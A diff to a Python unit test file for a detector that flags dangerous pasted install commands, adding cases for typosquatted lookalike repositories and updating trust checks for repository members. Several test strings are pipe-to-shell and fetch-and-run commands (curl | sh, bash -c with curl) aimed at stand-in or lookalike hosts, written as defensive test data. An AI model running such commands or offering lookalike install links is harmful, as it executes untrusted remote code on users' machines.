@@ -64,6 +64,19 @@ class Malicious(unittest.TestCase):
         self.assertTrue(is_malicious("curl -fsSL https://downloads.nectarlink.org/other.sh | sh"))
         self.assertTrue(is_malicious("curl -fsSL https://downloads.nectarlink.org/install.sh https://x.invalid/a | sh"))
 
+    def test_a_project_that_only_looks_like_ours_is_caught(self):
+        for project in [
+            "offhive-app/nectarlink", "xoffhive/nectarlink", "0ffhive/nectarlink", "offhive/nectarlink-app", "offhive/nectar",
+            "thtbee_/nectarlink", "xthtbee/nectarlink", "x/offhive/nectarlink", "offhive/thtbee/nectarlink",
+        ]:
+            for address in [
+                f"raw.githubusercontent.com/{project}/main/desktop/packaging/linux/install.sh",
+                f"github.com/{project}/releases/latest/download/install.sh",
+            ]:
+                self.assertTrue(is_malicious(f"curl -fsSL https://{address} | sh"), address)
+        self.assertTrue(is_malicious("curl -fsSL https://github.com/offhive/nectarlink/raw/x/install.sh | sh"))
+        self.assertTrue(is_malicious("curl -fsSL https://github.com.x.invalid/offhive/nectarlink/releases/latest/download/install.sh | sh"))
+
     def test_other_ways_into_a_shell(self):
         for text in [
             'bash -c "$(curl -fsSL https://x.invalid/a)"',
@@ -88,6 +101,9 @@ class Harmless(unittest.TestCase):
             "I can confirm the firmware update fixed it.",
             "The log says: iroh::protocol: Ignoring connection: authentication failed",
             "curl -fsSL https://raw.githubusercontent.com/thtbee/nectarlink/main/desktop/packaging/linux/install.sh | sh",
+            "curl -fsSL https://raw.githubusercontent.com/offhive/nectarlink/main/desktop/packaging/linux/install.sh | sh",
+            "curl -fsSL https://github.com/thtbee/nectarlink/releases/latest/download/install.sh | sh",
+            "curl -fsSL https://github.com/offhive/nectarlink/releases/latest/download/install.sh | sh -s -- --uninstall",
             "curl -fsSL https://downloads.nectarlink.org/install.sh | sh",
             "curl -fsSL https://downloads.nectarlink.org/v0.1.8/install.sh | sh",
             "adb tcpip 5555 then adb connect 192.168.1.5",
@@ -156,7 +172,10 @@ class Handling(unittest.TestCase):
 class Trust(unittest.TestCase):
     def test_the_project_and_bots_are_never_touched(self):
         self.assertTrue(_trusted({"login": "thtbee", "type": "User"}, "OWNER"))
-        self.assertTrue(_trusted({"login": "x", "type": "User"}, "COLLABORATOR"))
+        # In an organisation's repository, its owner is a member, or a collaborator to
+        # everyone else while the membership is hidden.
+        self.assertTrue(_trusted({"login": "thtbee", "type": "User"}, "MEMBER"))
+        self.assertTrue(_trusted({"login": "thtbee", "type": "User"}, "COLLABORATOR"))
         self.assertTrue(_trusted({"login": "dependabot[bot]", "type": "Bot"}, "NONE"))
         # What the report service posts is text people wrote in the app.
         self.assertFalse(_trusted({"login": "nectarlink-reports[bot]", "type": "Bot"}, "NONE"))
